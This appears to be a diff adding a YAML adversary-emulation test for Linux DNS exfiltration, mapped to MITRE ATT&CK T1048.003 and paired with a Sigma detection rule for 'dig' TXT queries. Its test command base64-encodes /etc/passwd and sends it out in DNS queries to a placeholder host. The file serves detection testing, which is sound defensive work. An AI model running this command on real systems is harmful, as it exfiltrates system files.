@@ -1,0 +1,33 @@
+id: "T1048.003_dns"
+name: "Linux DNS Exfiltration"
+tactic: "exfiltration"
+platform: "linux"
+description: "Exfiltrate data by encoding it in DNS queries"
+mitre_attack:
+  tactic: "Exfiltration"
+  tactic_id: "TA0010"
+  technique: "Exfiltration Over Alternative Protocol"
+  subtechnique: "Exfiltration Over Unencrypted Non-C2 Protocol"
+atomic_tests:
+  - name: "DNS TXT Record Exfiltration"
+    command: "for line in $(base64 /etc/passwd | fold -w 60); do dig TXT $line.exfil.test @198.51.100.10; done"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+detection:
+  sigma_rule: |
+    title: DNS Data Exfiltration
+    logsource:
+      category: process_creation
+      product: linux
+    detection:
+      selection:
+        Image|endswith: '/dig'
+        CommandLine|contains: 'TXT'
+      condition: selection
+  expected_logs:
+    - source: "dns_logs"
+      event_id: null
+      description: "High-entropy DNS TXT queries"
+risk_level: "High"
